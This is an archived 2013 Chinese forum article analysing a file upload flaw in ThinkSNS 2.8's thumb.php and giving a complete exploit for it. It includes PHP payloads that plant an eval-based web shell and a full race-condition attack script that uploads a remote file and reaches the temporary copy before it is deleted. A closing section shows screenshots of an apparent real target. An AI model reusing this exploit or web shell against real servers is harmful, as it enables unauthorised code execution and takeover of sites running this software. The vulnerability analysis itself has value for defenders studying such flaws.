@@ -1,0 +1,293 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Thinksns 2.8   文件上传漏洞分析&amp;完美利用</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Thinksns 2.8   文件上传漏洞分析&amp;完美利用</h1>
+
+<div class="meta">
+
+作者：wepeng
+
+<br>
+
+发布时间：2013-01-31 10:32:43
+
+<br>
+
+浏览：7659
+
+&nbsp;&nbsp;
+
+评论：65
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Thinksns 2.8   文件上传漏洞分析&amp;完美利用</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-01-31 10:32:43</span>
+<span class="meta_comments"><a href="articles-21872.html#comments">65</a></span>
+                        <span class="meta_author"><a href="members-profile-5825.html" title="wepeng" rel="author" class="article-meta-data"><i class="fa fa-user"></i>wepeng</a></span>
+                        <span class="meta_eyes">7659</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">一.&nbsp;&nbsp;Thinksns简介<br>
+ThinkSNS(简称TS)，是智士软件开源的开源微博、社交网络平台。采用PHP+MySQL技术平台，微博+应用的产品模式，通过应用、插件、风格包等丰富的机制来扩展功能，同时支持多种常见浏览器和移动客户端。拥有iphone、android客户端以及适合手机浏览的wap版界面，是建立社交网站、微博平台、移动互联网创业的首选二次开发平台。<br>
+ThinkSNS开始于20s08年，其间经历了从 1.0→1.6→2.0→2.5四个大版本的迭代，最新版本为V2.8。 ThinkSNS 致力于思考和探索web2.0思想在社交网络中的应用和实践，为个人以及中小企业提供以沟通和交流为核心的基础社交平台解决方案，力争成为更全面和完善的社会化网络服务商。<br>
+Thinksns的官方网站为<a href="https://www.t00ls.com/" target="_blank">http://www.thinksns.com</a>，下面我们通过官网上的案例截图了解下有哪些企业在使用Thinksns，从图中我们可以看出像华为宁波银行等重要企业都在使用。<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301311026863e5afeabd35736.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301311026863e5afeabd35736.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+二.&nbsp;&nbsp;文件上传漏洞分析<br>
+2.1&nbsp;&nbsp;漏洞版本<br>
+存在漏洞的版本为：最新的2.8稳定版。（其它版本没测试过）<br>
+下载URL:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.thinksns.com%2Fproduct.html" target="_blank">http://www.thinksns.com/product.html</a><br>
+截图：<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/130131102663f3aa103e7854dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/130131102663f3aa103e7854dc.png" class="size-full visible animated" width="480px"></a></div><br>
+2.2&nbsp;&nbsp;漏洞文件<br>
+存在漏洞的文件为：thumb.php。<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+2.3&nbsp;&nbsp;漏洞分析<br>
+2.3.1&nbsp;&nbsp;初步分析<br>
+我们先看一段代码：<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301311027f6436f7b4f5a5d7b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301311027f6436f7b4f5a5d7b.png" class="size-full visible animated" width="480px"></a></div><br>
+在第17行，我们可以看到，程序通过GET方式获取了url参数。18行只是进行了简单的一个过滤，对我们的攻击过程没有影响。<br>
+到26行，程序进行了一个判断，如果提交的不是本地（服务器端）文件就进入了28行。我们可以看到，在28行调用了GrabImage函数。最精彩的部分来了，现在我们来好好看看GrabImage函数里有什么。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301311027f92311c22c5f7d24.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301311027f92311c22c5f7d24.png" class="size-full visible animated" width="480px"></a></div><br>
+这里的$url变量是我们可控的。现在，我们看一下99和100行代码，通过控制$url变量，我们就可以控制$filename和$img的内容。接下来，我们再看一下104行，居然把$img的内容以$filename的文件名写入硬盘了。<br>
+<br>
+了解到这里我们就可以写exploit了。这个exploit分为以下几个部分。<br>
+1、&nbsp; &nbsp; &nbsp; &nbsp; 请求的URL。<br>
+为了生成php文件，只需要一个后缀名为php的文件就可以了。<br>
+例如：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fthumb.php%3Furl%3Dhttp%3A%2F%2F127.0.0.1%2FThinkSNS_V2.8_allinone_stable%2F123.php" target="_blank">http://127.0.0.1/thumb.php?url=http://127.0.0.1/ThinkSNS_V2.8_allinone_stable/123.php</a><br>
+<br>
+2、&nbsp; &nbsp; &nbsp; &nbsp; PHP文件的内容。<br>
+PHP文件的内容也是比较有讲究的，我们只要让PHP文件输出PHP小马（后门文件）就可以了。<br>
+PHP文件的内容如下：<br>
+&lt;?php echo "&lt;?php @eval(\$_POST[\"xpass\"]);?&gt;" ?&gt;<br>
+<br>
+测试：<br>
+1、&nbsp; &nbsp; &nbsp; &nbsp; 将第二步中的php文件上传到服务器。（测试中使用的是同一个服务器，实际攻击过程中只要使用一个可以访问到的服务器就可以了。这里是<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2FThinkSNS_V2.8_allinone_stable%2F123.php" target="_blank">http://127.0.0.1/ThinkSNS_V2.8_allinone_stable/123.php</a>）<br>
+2、&nbsp; &nbsp; &nbsp; &nbsp; 打开如下URL:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fthumb.php%3Furl%3Dhttp%3A%2F%2F127.0.0.1%2FThinkSNS_V2.8_allinone_stable%2F123.php" target="_blank">http://127.0.0.1/thumb.php?url=http://127.0.0.1/ThinkSNS_V2.8_allinone_stable/123.php</a><br>
+<br>
+测试结果：<br>
+&nbsp; &nbsp; &nbsp; &nbsp; 测试完成后没有发现服务器有文件生成，于是继续分析代码。<br>
+<br>
+2.3.2&nbsp;&nbsp;越挫越勇<br>
+最精彩的部分才刚刚开始，我们来看下面的代码：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/13013110275aeb0b839bfc474a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/13013110275aeb0b839bfc474a.png" class="size-full visible animated" width="480px"></a></div><br>
+大家看下78,79和90,91行。原来在程序的最后，程序把生成的临时文件删除了。删除了又怎么样，我们一样可以利用。现在就让我们来看看如何利用吧！<br>
+我们先梳理一下程序的流程：<br>
+PHP文件A上传 -》 PHP文件A写入临时目录 -》 删除PHP文件A。<br>
+现在我们来看看我的攻击流程：<br>
+PHP文件A上传 -》 php文件A写入临时目录 -》 访问PHP文件A-》生成PHP文件B-》删除PHP文件A。<br>
+<br>
+现在大家明白了吧！只要在文件A被删除之前访问文件A，通过文件A生成文件B，我们就可以成功上传文件了。<br>
+为了实现这个攻击过程，我们要执行以下几个步骤。<br>
+1、&nbsp; &nbsp; &nbsp; &nbsp; 准备如下PHP文件并上传到服务器（自己的）。<br>
+文件内容如下：<br>
+&lt;?php echo "&lt;?php fwrite(fopen('img.php','w'), '&lt;?php @eval(\$_POST[\"xpass\"]);?&gt;'); ?&gt;" ?&gt;<br>
+<br>
+2、&nbsp; &nbsp; &nbsp; &nbsp; 计算出临时的文件名：<br>
+这里我们可以看文件的99行（刚刚是不是没注意呀！）。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/130131102765e3c62d443e8491.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/130131102765e3c62d443e8491.png" class="size-full visible animated" width="480px"></a></div><br>
+3、&nbsp; &nbsp; &nbsp; &nbsp; 上传临时文件。<br>
+<br>
+4、&nbsp; &nbsp; &nbsp; &nbsp; 访问临时文件。<br>
+<br>
+但是这里有个问题，PHP脚本执行的速度是非常快的，如果手工来执行第三和第四步的话，那需要的反应速度该多快呀！所以必须写一个工具来代替人来提交数据，而且，为了增加第三步的执行时间，为第四步争取时间，我们需要给第一步所准备的PHP填充内容，经过测试，文件大小为300KB时成功率最高。（太小时间太短，太大可能传不上去。）<br>
+<br>
+Exploit文件内容如下：（这个我就不详细解释了）<br>
+&lt;?php<br>
+error_reporting(0);<br>
+set_time_limit(0);<br>
+ini_set("default_socket_timeout", 5);<br>
+<br>
+function http_send($host, $port, $headers) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $fp = fsockopen($host, $port);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (!$fp) die('Connection -&gt; fail');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; fputs($fp, $headers);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $fp;<br>
+}<br>
+<br>
+function http_recv($fp) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $ret="";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while (!feof($fp))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $ret.= fgets($fp, 1024);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; fclose($fp);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $ret;<br>
+}<br>
+<br>
+<br>
+print "\n#&nbsp;&nbsp;ThinkSns Arbitrary File Upload&nbsp; &nbsp;#\n";<br>
+print "# Discovered by 韦鲲鹏 #\n\n";<br>
+<br>
+if ($argc &lt; 4) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "Usage:&nbsp; &nbsp;php &lt;host&gt; &lt;path&gt; &lt;romote_url&gt;\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "Example: php localhost /thinksns/ http://localhost/test/123.php\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; die();<br>
+}<br>
+<br>
+$host = $argv[1];<br>
+$path = $argv[2];<br>
+$url = $argv[3];<br>
+$i=0;<br>
+<br>
+//上传数据包<br>
+$headers_up = "GET {$path}thumb.php?url=".$url." HTTP/1.1\r\n";<br>
+$headers_up .= "Host: ".$host."\r\n";<br>
+$headers_up .= "Connection: close\r\n\r\n";<br>
+echo $headers_up;<br>
+<br>
+<br>
+//临时文件访问数据包<br>
+$headers = "GET {$path}data/thumb_temp/".md5($url).strrchr($url,".")." HTTP/1.1\r\n";<br>
+$headers .= "Host: ".$host."\r\n";<br>
+$headers .= "Connection: close\r\n\r\n";<br>
+<br>
+echo $headers;<br>
+<br>
+while(++$i&lt;10) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; fclose(http_send($host, 80, $headers));<br>
+}<br>
+<br>
+fclose(http_send($host, 80, $headers_up));<br>
+<br>
+while(++$i&lt;50) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; fclose(http_send($host, 80, $headers));<br>
+}<br>
+<br>
+$headers = "GET {$path}data/thumb_temp/img.php HTTP/1.1\r\n";<br>
+$headers .= "Host: ".$host."\r\n";<br>
+$headers .= "Connection: close\r\n\r\n";<br>
+<br>
+$res=http_recv(http_send($host, 80, $headers));<br>
+if(preg_match('/200 OK/',$res)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "Success!\n\n";<br>
+} else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "Fail!\n\n";<br>
+}<br>
+<br>
+<br>
+?&gt;<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+三.&nbsp;&nbsp;实战<br>
+目标：<br>
+ <br>
+<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301311027b2df00ca7a437f7f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301311027b2df00ca7a437f7f.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301311027a858e8d5278db094.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301311027a858e8d5278db094.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5825.html"><span>wepeng</span></a><span class="posts">8篇文章</span><span class="posts">530篇回复</span><span class="verify"><img src="/images/certification.png" alt="广西大学（南宁） 学生" title="广西大学（南宁） 学生"></span>
+        <p><span class="vcard author"><span class="fn">http://www.weikunpeng.com/</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
